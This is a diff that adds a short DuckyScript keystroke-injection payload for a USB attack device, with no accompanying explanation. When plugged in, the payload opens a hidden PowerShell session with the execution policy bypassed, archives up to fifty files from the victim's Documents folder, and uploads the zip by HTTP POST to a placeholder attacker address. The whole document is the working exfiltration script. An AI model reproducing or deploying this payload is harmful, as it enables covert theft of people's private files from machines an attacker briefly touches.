@@ -1,0 +1,10 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "Get-ChildItem $env:USERPROFILE\Documents -Recurse
+STRING  -Depth 2 -EA 0|Where {$_.Length -lt 5MB -and $_.Name -notlike '~$*'}|Select -First
+STRING  50|Compress-Archive -Dest $env:TEMP\dc.zip
+STRING  -Force;$b=[guid]::NewGuid().ToString('N');$w=New-Object
+STRING  Net.WebClient;$w.UploadFile('http://#IP#:#PORT#/dc','POST',$env:TEMP+'\dc.zip')|Out-Null"
+ENTER
